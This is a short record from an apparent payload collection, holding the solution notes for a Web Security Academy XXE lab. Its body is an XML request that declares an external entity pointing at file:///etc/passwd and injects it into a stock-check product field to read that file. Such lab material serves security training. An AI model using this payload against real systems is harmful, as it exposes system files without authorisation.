@@ -1,0 +1,39 @@
+id: wsa/xxe-injection/lab-01/notes.xml
+title: notes.xml
+category: Payloads
+tool: null
+vuln_class: Xxe Injection
+tags:
+- wsa
+- xxe-injection
+- xml
+source_repo: Web-Security-Academy-Series
+source_path: xxe-injection/lab-01/notes.xml
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/xxe-injection/lab-01/notes.xml
+source_license: GPL-3.0-or-later
+upstream_hash: 326080a99034e4c354e266236540cc625599cd77e3fa450b7821074de233aeed
+ingest_hash: e9c7d52b840d018303e9cd31f652b0bef39b195e9a325c74d1c494b4873993fc
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  # notes.xml
+
+  ```xml
+  <!-- Lab 1 - Exploiting XXE using external entities to retrieve files
+
+  Target Goal - Exploit XXE injection to retrieve the contents of the /etc/passwd file.
+
+  Solution: -->
+
+  <?xml version="1.0" encoding="UTF-8"?>
+    <!DOCTYPE foo [ <!ENTITY xxe SYSTEM "file:///etc/passwd"> ]>
+  <stockCheck>
+    <productId>
+      &xxe;
+    </productId>
+    <storeId>
+      1
+    </storeId>
+  </stockCheck>
+  ```
